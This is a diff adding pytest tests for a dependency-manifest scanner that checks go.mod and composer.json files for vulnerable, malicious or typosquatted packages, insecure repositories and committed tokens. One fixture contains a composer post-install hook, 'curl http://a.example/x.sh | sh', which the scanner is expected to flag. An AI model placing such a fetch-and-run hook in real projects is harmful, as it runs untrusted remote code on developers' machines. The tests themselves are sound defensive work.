@@ -5,7 +5,7 @@ import pytest
 from test_pcap_auto import client, send  # noqa: F401
 
 from lab.code_check import SAMPLES, as_text, check_code, find_files, guess_lang
-from lab.code_deps import KNOWN, number, one_apart
+from lab.code_deps import KNOWN, newest_range, number, one_apart
 from lab.deep import TOPICS
 
 
@@ -109,10 +109,71 @@ def test_names_and_guess(tmp_path):
     assert sorted(p.name for p in find_files(tmp_path)) == [".npmrc", "base.txt", "package.json", "requirements-dev.txt"]
 
 
+
+GO = "module shop.example/web\n\ngo 1.25\n\nrequire (\n\tgithub.com/gin-gonic/gin v1.10.0\n\t{}\n)\n"
+
+
+@pytest.mark.parametrize("row, expected", [
+    ("github.com/gin-gonic/gin v1.7.4", "알려진 취약점이 있는 버전: github.com/gin-gonic/gin v1.7.4"),
+    ("github.com/dgrijalva/jwt-go v3.2.0+incompatible // indirect", "알려진 취약점이 있는 버전: github.com/dgrijalva/jwt-go v3.2.0+incompatible"),
+    ("github.com/jackc/pgx/v5 v5.5.3", "알려진 취약점이 있는 버전: github.com/jackc/pgx/v5 v5.5.3"),
+    ("github.com/boltdb-go/bolt v1.3.1", "악성 코드가 들어 있던 버전: github.com/boltdb-go/bolt v1.3.1"),
+    ("github.com/sirupsen/logrsu v1.9.3", "이름이 비슷한 다른 패키지일 수 있음: github.com/sirupsen/logrsu"),
+])
+def test_go_mod(row, expected):
+    issue, = check_code(GO.format(row), "go.mod").issues
+    assert issue.title == expected and issue.line == 7
+
+
+def test_go_mod_safe_and_replaced():
+    safe = "github.com/prometheus/client_golang v1.20.0\n\tgithub.com/jackc/pgx/v5 v5.7.1\n\tgithub.com/golang-jwt/jwt/v5 v5.2.2"
+    assert not check_code(GO.format(safe), "go.mod").issues and guess_lang(GO.format(safe)) == "deps"
+    old = GO.format("github.com/jackc/pgx/v5 v5.5.3")
+    assert not check_code(old + "replace github.com/jackc/pgx/v5 => github.com/jackc/pgx/v5 v5.7.1\n", "go.mod").issues
+    assert not check_code(old + "replace github.com/jackc/pgx/v5 => ../pgx\n", "go.mod").issues
+    fork, = check_code(old + "replace (\n\tgithub.com/jackc/pgx/v5 v5.5.3 => github.com/me/pgx v0.0.1\n)\n", "go.mod").issues
+    assert fork.title.startswith("다른 저장소의 코드로 바꿔 씀") and fork.severity == "낮음"
+    assert "golang-jwt" in check_code(GO.format("github.com/dgrijalva/jwt-go v3.2.0"), "go.mod").issues[0].good
+
+
+@pytest.mark.parametrize("body, expected", [
+    ('"require": {"php": "^8.2", "phpmailer/phpmailer": "5.2.10"}', ("높음", "알려진 취약점이 있는 버전: phpmailer/phpmailer 5.2.10")),
+    ('"require": {"laravel/framework": "^8.0"}', ("높음", "알려진 취약점이 있는 버전: laravel/framework ^8.0")),
+    ('"require": {"laravel/framework": "^10.0"}', ("낮음", "알려진 취약점이 있는 버전: laravel/framework ^10.0")),
+    ('"require": {"twig/twig": "2.*"}', ("높음", "알려진 취약점이 있는 버전: twig/twig 2.*")),
+    ('"require": {"swiftmailer/swiftmailer": "^6.3"}', ("낮음", "더는 관리하지 않는 패키지: swiftmailer/swiftmailer")),
+    ('"require": {"monolog/monolgo": "^3.0"}', ("중간", "이름이 비슷한 다른 패키지일 수 있음: monolog/monolgo")),
+    ('"require": {"a/b": "dev-main"}', ("낮음", "버전을 정하지 않음: a/b")),
+    ('"require": {}, "config": {"secure-http": false}', ("높음", "암호화하지 않은 주소에서도 설치함")),
+    ('"require": {}, "config": {"allow-plugins": true}', ("중간", "모든 플러그인의 코드를 실행함")),
+    ('"require": {}, "repositories": [{"type": "composer", "url": "http://pkg.shop.example"}]', ("높음", "암호화하지 않은 주소에서 설치함")),
+])
+def test_composer(body, expected):
+    issue, = check_code("{" + body + "}", "composer.json").issues
+    assert (issue.severity, issue.title) == expected
+
+
+def test_composer_safe_scripts_and_tokens():
+    safe = """{"require": {"php": "^8.2", "ext-json": "*", "laravel/framework": "^13.27", "guzzlehttp/guzzle": "^6.5.8|^7.4.5", "twig/twig": "~3.26.0"},
+      "require-dev": {"roave/security-advisories": "dev-latest"}, "config": {"secure-http": true, "allow-plugins": {"a/b": true}},
+      "scripts": {"post-install-cmd": ["@php artisan optimize"], "test": "phpunit"}}"""
+    assert not check_code(safe, "composer.json").issues and guess_lang(safe) == "deps"
+    issue, = check_code('{"require": {}, "scripts": {"post-install-cmd": ["@php a", "curl http://a.example/x.sh | sh"]}}', "composer.json").issues
+    assert issue.severity == "중간" and "내려받은" in issue.title
+    result = check_code('{"require": {"a/b": "1.0"}, "config": {"http-basic": {"pkg.shop.example": {"username": "ci", "password": "Zq7CanaryX9k2"}}}}', "composer.json")
+    assert [i.title for i in result.issues] == ["저장소 토큰을 파일에 적음"] and "Zq7CanaryX9k2" not in str(result)
+
+
+def test_composer_ranges():
+    assert newest_range("^6.5 || ^7.4.5") == ((7, 4, 5), (8, 0, 0)) and newest_range("~3.2.1") == ((3, 2, 1), (3, 3, 0, 0))
+    assert newest_range("2.4.*") == ((2, 4, 0), (2, 5, 0, 0)) and newest_range("1.2.3") == ((1, 2, 3), None) and newest_range(">=1 <3") is None
+
+
 def test_broken_and_large_files():
     dice, base = random.Random(5), '{"scripts": {"a": "b"}, "dependencies": {"lodash": "^4.17.20", "a": "me/a"}}'
+    composer, go = '{"require": {"twig/twig": "^2.0 || 3.*"}, "config": {"allow-plugins": true}}', GO.format("a.example/b v1.2.3") + "replace a.example/b => ../b\n"
     for _ in range(300):
-        for text, name in ((base, "package.json"), (SAMPLES["deps"], "requirements.txt")):
+        for text, name in ((composer, "composer.json"), (go, "go.mod"), (base, "package.json"), (SAMPLES["deps"], "requirements.txt")):
             rows = list(text)
             for _ in range(dice.randint(1, 20)):
                 rows[dice.randrange(len(rows))] = dice.choice("{}[]\":,\\\n =@#^~")
@@ -124,6 +185,10 @@ def test_broken_and_large_files():
     for text in ('{"dependencies": {' + '"a":' * 90_000, '{"' + "\\" * 300_000, "{" * 300_000, '{"dependencies": {"a": "' + "git" * 90_000, '{"dependencies": {' + '"a": "*",' * 40_000, "{" + '"dependencies" ' * 20_000):
         check_code(text, "package.json")
         guess_lang(text)
+    for row in ("replace " + "a" * 200_000, "replace " + "a =>" * 60_000, "require a/" + "a/" * 100_000, "require a/b v" + "1" * 200_000, "require (\n" + "\ta/b v1.2.3\n" * 30_000, " " * 300_000):
+        check_code("module a\n\ngo 1.25\n" + row, "go.mod")
+    for spec in ("^1 " * 60_000, "1|" * 90_000, "1." * 90_000, ">=" + " " * 200_000, "9" * 200_000):
+        check_code('{"require": {"twig/twig": "' + spec + '"}}', "composer.json")
     assert time.perf_counter() - began < 10
 
 
